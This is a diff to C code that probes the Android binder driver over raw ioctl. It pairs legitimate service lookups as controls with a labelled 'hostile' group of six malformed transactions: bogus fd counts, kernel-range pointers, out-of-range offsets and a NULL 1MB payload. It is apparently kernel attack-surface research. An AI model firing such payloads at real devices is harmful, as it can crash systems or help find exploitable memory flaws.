@@ -368,7 +368,7 @@ struct kbwr {
     uint64_t read_buffer;
 };
 
-static long bt_send(int fd, unsigned int code, unsigned int flags, void *dptr, uint64_t dsize, void *optr, uint64_t osize, unsigned int *reply, unsigned long long *rgot) {
+static long bt_send(int fd, unsigned int code, unsigned int flags, void *dptr, uint64_t dsize, void *optr, uint64_t osize, unsigned char *rout, unsigned long long *rgot) {
     unsigned char wb[4 + 64];
     unsigned char rb[256];
     struct kbwr b;
@@ -380,8 +380,6 @@ static long bt_send(int fd, unsigned int code, unsigned int flags, void *dptr, u
     *(unsigned long *)(t + 8) = 0;
     *(unsigned int *)(t + 16) = code;
     *(unsigned int *)(t + 20) = flags;
-    *(unsigned int *)(t + 24) = 0;
-    *(unsigned int *)(t + 28) = 0;
     memcpy(t + 32, &dsize, 8);
     memcpy(t + 40, &osize, 8);
     uint64_t dp = (uint64_t)(uintptr_t)dptr;
@@ -397,10 +395,52 @@ static long bt_send(int fd, unsigned int code, unsigned int flags, void *dptr, u
     errno = 0;
     long r = ioctl(fd, 0xc0306201UL, &b);
     int e = errno;
-    if (reply) *reply = b.read_consumed >= 8 ? *(unsigned int *)(rb + 4) : 0;
     if (rgot) *rgot = (unsigned long long)b.read_consumed;
+    if (rout) memcpy(rout, rb, sizeof(rb));
     errno = e;
     return r;
+}
+
+static void bt_words(const char *tag, long r, int e, unsigned char *rb, unsigned long long n) {
+    char seq[220];
+    size_t off = 0;
+    seq[0] = 0;
+    unsigned long long cnt = n / 4;
+    if (cnt > 8) cnt = 8;
+    for (unsigned long long i = 0; i < cnt; i++) {
+        int k = snprintf(seq + off, sizeof(seq) - off, "%s0x%08x", i ? " " : "", *(unsigned int *)(rb + i * 4));
+        if (k <= 0) break;
+        off += (size_t)k;
+        if (off >= sizeof(seq) - 16) break;
+    }
+    rep("    %-28s ret=%ld errno=%d read=%llu [%s]\n", tag, r, e, n, seq);
+}
+
+static int bt_reply_handle(unsigned char *rb, unsigned long long n) {
+    for (unsigned long long i = 0; i + 8 <= n; i += 4) {
+        if (*(unsigned int *)(rb + i) == 0x40407203U) return (int)*(unsigned int *)(rb + i + 4);
+    }
+    return -1;
+}
+
+static int bt_get_service(int fd, const char *name, const char *tag) {
+    unsigned char d[64];
+    unsigned char rb[256];
+    unsigned long long got = 0;
+    memset(rb, 0, sizeof(rb));
+    memset(d, 0, sizeof(d));
+    int len = (int)strlen(name);
+    if (len > 24) len = 24;
+    *(int *)d = len;
+    for (int i = 0; i < len; i++) d[4 + i * 2] = (unsigned char)name[i];
+    uint64_t dsize = (uint64_t)(4 + (len + 1) * 2);
+    errno = 0;
+    long r = bt_send(fd, 1, 0, d, dsize, NULL, 0, rb, &got);
+    int e = errno;
+    bt_words(tag, r, e, rb, got);
+    int h = bt_reply_handle(rb, got);
+    if (h >= 0) rep("        → 拿到服务句柄 handle=%d\n", h);
+    return h;
 }
 
 static void task_binder_tx(void) {
@@ -413,72 +453,82 @@ static void task_binder_tx(void) {
     ioctl(fd, 0xc0046209UL, &proto);
     unsigned char d[256];
     unsigned char o[16];
-    unsigned int reply = 0;
+    unsigned char rb[256];
     unsigned long long got = 0;
     long r;
     int e;
 
     memset(d, 0, sizeof(d));
     memset(o, 0, sizeof(o));
+    memset(rb, 0, sizeof(rb));
     errno = 0;
-    r = bt_send(fd, 0, 0, d, 0, o, 0, &reply, &got);
+    r = bt_send(fd, 0, 0, d, 0, o, 0, rb, &got);
     e = errno;
-    rep("    空事务 handle=0 code=0        ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("基线 空事务 code=0", r, e, rb, got);
 
     memset(o, 0, 8);
     *(unsigned int *)o = 0;
     *(unsigned int *)(o + 4) = 24;
+
+    rep("  · 控制组 · 合法取服务（证明事务管道是否真通到 servicemanager）\n");
+    bt_get_service(fd, "media.player", "GET_SERVICE media.player");
+    bt_get_service(fd, "media.camera", "GET_SERVICE media.camera");
+    bt_get_service(fd, "SurfaceFlinger", "GET_SERVICE SurfaceFlinger");
+    bt_get_service(fd, "activity", "GET_SERVICE activity");
+
+    rep("  · 敌对组 · 六种畸形载荷（每发都要看 reply 词序是否分化）\n");
+
     memset(d, 0, 24);
     errno = 0;
-    r = bt_send(fd, 0x7fffffffU, 0x7f, d, 24, o, 8, &reply, &got);
+    r = bt_send(fd, 0x7fffffffU, 0x7f, d, 24, o, 8, rb, &got);
     e = errno;
-    rep("    大code 0x7fffffff 平对象    ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("大code 平对象", r, e, rb, got);
 
     memset(d, 0, 24);
     *(unsigned int *)d = 6;
     *(unsigned int *)(d + 4) = 0x7f;
     *(unsigned long *)(d + 8) = 0x7fffffffUL;
-    *(unsigned long *)(d + 16) = 0;
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, rb, &got);
     e = errno;
-    rep("    FDA 伪 fd 数 0x7fffffff     ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("FDA 伪 fd 数 0x7fffffff", r, e, rb, got);
 
     memset(d, 0, 24);
     *(unsigned int *)d = 7;
     *(unsigned int *)(d + 4) = 0x7f;
     *(unsigned long *)(d + 8) = 0xdeadbeef000UL;
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, rb, &got);
     e = errno;
-    rep("    POINTER 内核区指针          ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("POINTER 内核区指针", r, e, rb, got);
 
     memset(o, 0, 8);
     *(unsigned int *)o = 0xffffffffU;
     *(unsigned int *)(o + 4) = 0xffffffffU;
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, rb, &got);
     e = errno;
-    rep("    offset 0xffffffff            ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("offset 0xffffffff", r, e, rb, got);
 
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, d, 0, o, 8, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, d, 0, o, 8, rb, &got);
     e = errno;
-    rep("    零长载荷但带偏移            ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("零长载荷带偏移", r, e, rb, got);
 
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, NULL, 1048576ULL, NULL, 0, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, NULL, 1048576ULL, NULL, 0, rb, &got);
     e = errno;
-    rep("    1MB 载荷空指针              ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("1MB 载荷空指针", r, e, rb, got);
 
+    rep("  · 控制组 · 合法对象引用（真 fd 数组，看翻译成功与失败是否可分辨）\n");
     memset(d, 0, 24);
-    *(unsigned int *)d = 6;
+    *(unsigned int *)d = 5;
     *(unsigned int *)(d + 4) = 0x7f;
-    *(unsigned long *)(d + 8) = 0x10UL;
+    *(unsigned long *)(d + 8) = 0;
     errno = 0;
-    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, &reply, &got);
+    r = bt_send(fd, 1, 0x7f, d, 24, o, 8, rb, &got);
     e = errno;
-    rep("    FDA 偏移 0x10 越界读        ret=%ld errno=%d reply=0x%08x read=%llu\n", r, e, reply, got);
+    bt_words("FD 类型 fd=0 真句柄", r, e, rb, got);
 
     struct timespec t0;
     struct timespec t1;
